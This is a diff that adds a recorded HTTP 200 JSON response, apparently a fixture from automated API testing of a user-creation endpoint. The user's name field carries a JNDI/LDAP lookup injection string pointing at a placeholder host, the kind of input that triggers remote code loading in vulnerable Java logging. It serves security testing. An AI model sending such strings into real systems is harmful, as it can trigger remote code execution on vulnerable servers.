@@ -1,0 +1,18 @@
+HTTP 200
+date: Sun, 27 Dec 2026 07:55:12 GMT
+server: uvicorn
+content-length: 168
+content-type: application/json
+x-content-type-options: nosniff
+x-frame-options: DENY
+cache-control: no-store
+x-request-id: fadba862fa284288ae490f2236067246
+
+{
+  "id": 19,
+  "name": "N ${jndi:ldap://x.test/a}",
+  "email": "autotest_02f37036_gw2_user_24@example.test",
+  "age": 50,
+  "role": "user",
+  "created_at": "2026-12-27T07:55:13.736883+00:00"
+}
